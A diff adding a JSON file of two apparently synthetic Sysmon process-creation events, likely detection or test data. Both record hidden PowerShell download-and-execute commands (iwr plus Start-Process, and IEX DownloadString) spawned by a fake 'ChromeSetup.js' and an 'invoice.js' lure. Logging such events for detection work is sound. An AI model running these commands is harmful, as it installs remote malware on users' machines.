@@ -1,0 +1,22 @@
+[
+  {
+    "EventID": 1,
+    "UtcTime": "2026-10-15 19:55:50.114",
+    "Computer": "CYM-DEN-W10-042.cymbal.corp",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell.exe -NoProfile -WindowStyle Hidden -Command \"iwr 'https://static.cdn-updater-distribution.net/assets/d27e15eb.png' -OutFile $env:TEMP\\d27e15eb.exe; Start-Process $env:TEMP\\d27e15eb.exe\"",
+    "ParentImage": "C:\\Windows\\System32\\wscript.exe",
+    "ParentCommandLine": "\"C:\\Windows\\System32\\WScript.exe\" \"C:\\Users\\marcus.vance\\AppData\\Local\\Temp\\Temp1_ChromeSetup_v124.zip\\ChromeSetup.js\"",
+    "User": "CYMBAL\\marcus.vance"
+  },
+  {
+    "EventID": 1,
+    "UtcTime": "2026-10-16 10:02:13.870",
+    "Computer": "CYM-DEN-W10-051.cymbal.corp",
+    "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "CommandLine": "powershell -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.23/a.ps1')\"",
+    "ParentImage": "C:\\Windows\\System32\\cscript.exe",
+    "ParentCommandLine": "cscript.exe C:\\Users\\l.peeters\\Downloads\\invoice.js",
+    "User": "CYMBAL\\l.peeters"
+  }
+]
